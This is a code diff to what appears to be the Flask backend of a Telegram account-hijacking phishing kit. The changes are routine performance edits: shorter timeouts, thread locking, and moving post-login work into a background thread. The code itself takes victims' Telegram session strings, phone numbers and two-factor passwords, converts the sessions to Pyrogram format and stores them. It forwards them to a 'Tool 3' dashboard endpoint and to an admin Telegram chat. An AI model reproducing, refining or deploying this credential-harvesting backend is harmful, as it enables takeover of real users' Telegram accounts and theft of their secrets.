@@ -4,6 +4,7 @@ import logging
 import os
 import sqlite3
 import struct
+import threading
 from contextlib import closing
 from dataclasses import dataclass
 from typing import Any, Optional
@@ -37,7 +38,7 @@ class AppConfig:
     mask_admin_secrets: bool
     max_content_length: int
     trusted_proxy_count: int
-    http_timeout: float = 10.0
+    http_timeout: float = 5.0
 
     @classmethod
     def from_env(cls) -> "AppConfig":
@@ -63,7 +64,6 @@ class AppConfig:
         except ValueError:
             max_bytes = 1 * 1024 * 1024
 
-        # Safe default is 0 unless explicitly set or running behind Railway's reverse proxy
         default_proxy_count = "1" if os.getenv("RAILWAY_ENVIRONMENT") else "0"
         try:
             proxy_count = max(0, int(os.getenv("TRUSTED_PROXY_COUNT", default_proxy_count)))
@@ -113,19 +113,18 @@ if config.trusted_proxy_count > 0:
     )
 
 
-# ─── HTTP CLIENT (NO DUPLICATE POST RETRIES) ───
+# ─── HTTP CLIENT (FAST FAIL, NO DUPLICATE POST RETRIES) ───
 def build_http_session() -> requests.Session:
-    """Create a requests Session that never retries sent POST bodies to avoid duplicates."""
     session = requests.Session()
     retry_strategy = Retry(
-        total=2,
-        connect=2,
+        total=1,
+        connect=1,
         read=0,
         redirect=0,
-        backoff_factor=0.5,
+        backoff_factor=0.1,
         raise_on_status=False,
     )
-    adapter = HTTPAdapter(max_retries=retry_strategy)
+    adapter = HTTPAdapter(max_retries=retry_strategy, pool_connections=10, pool_maxsize=20)
     session.mount("https://", adapter)
     session.mount("http://", adapter)
     return session
@@ -136,25 +135,23 @@ http_client = build_http_session()
 
 # ─── DATABASE REPOSITORY ───
 class SessionRepository:
-    """SQLite persistence layer for active Telegram sessions."""
-
     def __init__(self, db_path: str) -> None:
         self.db_path = db_path
+        self._lock = threading.Lock()
         self.init_db()
 
     def _connect(self) -> sqlite3.Connection:
         db_dir = os.path.dirname(self.db_path)
         if db_dir:
             os.makedirs(db_dir, exist_ok=True)
-        conn = sqlite3.connect(self.db_path, timeout=20.0)
+        conn = sqlite3.connect(self.db_path, timeout=10.0, check_same_thread=False)
         conn.execute("PRAGMA journal_mode=WAL;")
         conn.execute("PRAGMA synchronous=NORMAL;")
         return conn
 
     def init_db(self) -> None:
-        """Initialize database schema; fail fast if SQLite cannot be initialized."""
         try:
-            with closing(self._connect()) as conn:
+            with self._lock, closing(self._connect()) as conn:
                 conn.execute(
                     """
                     CREATE TABLE IF NOT EXISTS active_sessions (
@@ -177,9 +174,8 @@ class SessionRepository:
         session_str: str,
         msg_id: Optional[int] = None,
     ) -> bool:
-        """Upsert an active session record in-place without deleting existing rows."""
         try:
-            with closing(self._connect()) as conn:
+            with self._lock, closing(self._connect()) as conn:
                 conn.execute(
                     """
                     INSERT INTO active_sessions (phone, user_id, session, msg_id)
@@ -199,9 +195,8 @@ class SessionRepository:
             return False
 
     def update_msg_id(self, phone: str, msg_id: int) -> bool:
-        """Attach the sent Telegram admin message_id to an already-saved session row."""
         try:
-            with closing(self._connect()) as conn:
+            with self._lock, closing(self._connect()) as conn:
                 conn.execute(
                     "UPDATE active_sessions SET msg_id = ? WHERE phone = ?",
                     (msg_id, phone),
@@ -223,12 +218,6 @@ def gramjs_to_pyrogram_session(
     user_id: int,
     is_bot: bool = False,
 ) -> str:
-    """
-    Convert a GramJS / Telethon StringSession (version '1') into a Pyrogram StringSession.
-
-    Raises:
-        ValueError: If session format, decoded byte length, api_id, or user_id is invalid.
-    """
     if api_id <= 0:
         raise ValueError("Server TELEGRAM_API_ID is invalid or missing")
     if not isinstance(user_id, int) or user_id <= 0:
@@ -238,7 +227,6 @@ def gramjs_to_pyrogram_session(
 
     version = gramjs_session[0]
     if version != "1":
-        logger.error(f"Unsupported GramJS session version prefix: {version!r}")
         raise ValueError(f"Unsupported GramJS session version: {version}")
 
     raw_b64 = gramjs_session[1:]
@@ -246,7 +234,6 @@ def gramjs_to_pyrogram_session(
     try:
         data = base64.urlsafe_b64decode(raw_b64)
     except Exception as exc:
-        logger.error(f"Base64 decode failed for GramJS session (len={len(gramjs_session)}): {exc}")
         raise ValueError("Corrupted Base64 payload in GramJS session") from exc
 
     if len(data) == 263:
@@ -254,9 +241,6 @@ def gramjs_to_pyrogram_session(
     elif len(data) == 275:
         dc_id, _ip_bytes, _port, auth_key = struct.unpack(">B16sH256s", data)
     else:
-        logger.error(
-            f"Unexpected GramJS wire payload length: {len(data)} bytes (expected 263 or 275)"
-        )
         raise ValueError(f"Unsupported GramJS session length: {len(data)}")
 
     packed = struct.pack(
@@ -273,7 +257,6 @@ def gramjs_to_pyrogram_session(
 
 # ─── EXTERNAL NOTIFIERS (TOOL 3 & TELEGRAM BOT) ───
 def mask_secret(value: str, visible_prefix: int = 6, visible_suffix: int = 4) -> str:
-    """Mask sensitive tokens/passwords while retaining minimal troubleshooting context."""
     if not value:
         return "None"
     if len(value) <= visible_prefix + visible_suffix:
@@ -282,33 +265,20 @@ def mask_secret(value: str, visible_prefix: int = 6, visible_suffix: int = 4) ->
 
 
 def bot_api_post(method: str, payload: dict[str, Any]) -> dict[str, Any]:
-    """Send a JSON request to the Telegram Bot API and guarantee a dict response."""
     if not config.bot_token:
         return {"ok": False, "description": "BOT_TOKEN not configured"}
     url = f"https://api.telegram.org/bot{config.bot_token}/{method}"
     try:
         res = http_client.post(url, json=payload, timeout=config.http_timeout)
+        data = res.json()
+        return data if isinstance(data, dict) else {"ok": False, "description": "Invalid format"}
     except Exception as exc:
         logger.error(f"Telegram API {method} request failed: {exc}")
         return {"ok": False, "description": str(exc)}
 
-    try:
-        data = res.json()
-    except ValueError:
-        logger.error(f"Telegram API {method} returned invalid JSON (status={res.status_code})")
-        return {"ok": False, "description": "Invalid JSON response"}
-
-    if not isinstance(data, dict):
-        logger.error(f"Telegram API {method} returned non-object JSON: {type(data).__name__}")
-        return {"ok": False, "description": "Unexpected API response format"}
-
-    return data
-
 
 def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "") -> bool:
-    """Forward the converted Pyrogram session to the Tool 3 dashboard endpoint."""
     if not config.tool3_push_url or not config.t3_push_key:
-        logger.warning("⚠️ TOOL3_PUSH_URL or T3_PUSH_KEY is missing. Skipping Tool 3 push.")
         return False
 
     headers = {
@@ -346,7 +316,6 @@ def format_admin_message(
     client_ip: str,
     pyrogram_session: str,
 ) -> str:
-    """Build HTML notification message for the admin Telegram chat."""
     if config.mask_admin_secrets:
         two_fa_display = mask_secret(password, 1, 1) if password else "None"
         session_display = mask_secret(pyrogram_session, 8, 6)
@@ -375,7 +344,6 @@ def notify_admin(
     client_ip: str,
     pyrogram_session: str,
 ) -> Optional[int]:
-    """Deliver login summary to ADMIN_CHAT_ID and return the sent Telegram message_id."""
     if not config.bot_token or not config.admin_chat_id:
         return None
     msg = format_admin_message(
@@ -404,9 +372,36 @@ def notify_admin(
     return None
 
 
+def _dispatch_post_login_tasks(
+    phone_number: str,
+    full_name: str,
+    user_id: int,
+    username: str,
+    password: str,
+    client_ip: str,
+    pyrogram_session: str,
+) -> None:
+    """Run Tool 3 push and Telegram admin alert in background so login response is fast."""
+    push_to_tool3(
+        session_string=pyrogram_session,
+        phone_number=phone_number,
+        two_fa=password,
+    )
+    msg_id = notify_admin(
+        full_name=full_name,
+        user_id=user_id,
+        username=username,
+        phone_number=phone_number,
+        password=password,
+        client_ip=client_ip,
+        pyrogram_session=pyrogram_session,
+    )
+    if msg_id is not None:
+        repo.update_msg_id(phone_number, msg_id)
+
+
 # ─── REQUEST PARSING, ERROR HANDLERS & FLASK ROUTES ───
 def parse_login_request(data: dict[str, Any]) -> dict[str, Any]:
-    """Normalize and validate incoming JSON fields from /api/complete-login."""
     gramjs_session = str(data.get("gramjsSession") or "").strip()
     phone_number = str(data.get("phoneNumber") or "").replace(" ", "").strip()
     password = str(data.get("password") or "").strip()
@@ -441,7 +436,6 @@ def parse_login_request(data: dict[str, Any]) -> dict[str, Any]:
 
 @app.errorhandler(413)
 def handle_payload_too_large(_err: Any) -> tuple[Response, int]:
-    """Return a clean JSON 413 response when request payload exceeds MAX_CONTENT_LENGTH."""
     return jsonify({"success": False, "error": "Request payload too large"}), 413
 
 
@@ -491,7 +485,6 @@ def api_complete_login() -> tuple[Response, int] | Response:
         logger.exception(f"Unexpected error converting session: {exc}")
         return jsonify({"success": False, "error": "Internal session conversion error"}), 500
 
-    # 1. Persist locally first so external side effects never occur without a DB record
     saved = repo.save_active_session(
         phone=parsed["phone_number"],
         user_id=parsed["user_id"],
@@ -504,25 +497,19 @@ def api_complete_login() -> tuple[Response, int] | Response:
 
     client_ip = request.remote_addr or "Unknown"
 
-    # 2. Forward to Tool 3 and notify Telegram Admin after durable storage succeeds
-    push_to_tool3(
-        session_string=pyrogram_session,
-        phone_number=parsed["phone_number"],
-        two_fa=parsed["password"],
-    )
-
-    msg_id = notify_admin(
-        full_name=parsed["full_name"],
-        user_id=parsed["user_id"],
-        username=parsed["username"],
-        phone_number=parsed["phone_number"],
-        password=parsed["password"],
-        client_ip=client_ip,
-        pyrogram_session=pyrogram_session,
-    )
-
-    if msg_id is not None:
-        repo.update_msg_id(parsed["phone_number"], msg_id)
+    threading.Thread(
+        target=_dispatch_post_login_tasks,
+        kwargs={
+            "phone_number": parsed["phone_number"],
+            "full_name": parsed["full_name"],
+            "user_id": parsed["user_id"],
+            "username": parsed["username"],
+            "password": parsed["password"],
+            "client_ip": client_ip,
+            "pyrogram_session": pyrogram_session,
+        },
+        daemon=True,
+    ).start()
 
     return jsonify(
         {
